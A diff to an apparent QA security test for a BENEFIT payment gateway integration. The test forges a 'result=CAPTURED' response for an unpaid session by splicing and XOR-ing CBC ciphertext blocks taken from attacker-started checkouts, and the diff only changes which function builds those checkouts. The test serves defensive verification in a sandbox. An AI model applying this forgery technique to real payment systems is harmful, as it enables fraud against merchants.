@@ -41,7 +41,9 @@ describe("QA: BENEFIT response forgery without the resource key", () => {
 
   it("a shopper can make their own unpaid session read as CAPTURED for the full amount", async () => {
     const ref = "payses_01JQAVICTIMSESSION0001"
-    const victim = await benefit.createCheckout(creds, "sandbox", { reference: ref, amount: 25, currency: "bhd", return_url: RETURN(ref) })
+    // Re-review R2 closed BENEFIT checkout (benefit.createCheckout now refuses), so the request ciphertexts the attacker
+    // would see come from the same request builder (buildBenefitCheckout). The attack on fetchStatus is unchanged.
+    const victim = await require("../gateways/benefit").buildBenefitCheckout(creds, "sandbox", { reference: ref, amount: 25, currency: "bhd", return_url: RETURN(ref) })
     const pwLen = creds.tranportal_password.length // in practice: try each length 1..32, at most 32x the attempts
     const { ct } = pairs(victim.redirect_url, ref, "25.000", pwLen)
     const T = Buffer.concat([Buffer.from("result=CAPTURED"), Buffer.from([1])]) // valid PKCS#7 final block
@@ -50,7 +52,7 @@ describe("QA: BENEFIT response forgery without the resource key", () => {
     for (let n = 0; n < 400 && !forged; n++) {
       // Other checkouts the attacker starts (no BENEFIT call is made for payment_init).
       const r2 = `payses_01JQATTACKER${String(n).padStart(6, "0")}`
-      const co = await benefit.createCheckout(creds, "sandbox", { reference: r2, amount: 1, currency: "bhd", return_url: RETURN(r2) })
+      const co = await require("../gateways/benefit").buildBenefitCheckout(creds, "sandbox", { reference: r2, amount: 1, currency: "bhd", return_url: RETURN(r2) })
       for (const p of pairs(co.redirect_url, r2, "1.000", pwLen).out) {
         const candidate = Buffer.concat([ct, xor(p.i, T), p.c]).toString("hex")
         attempts++
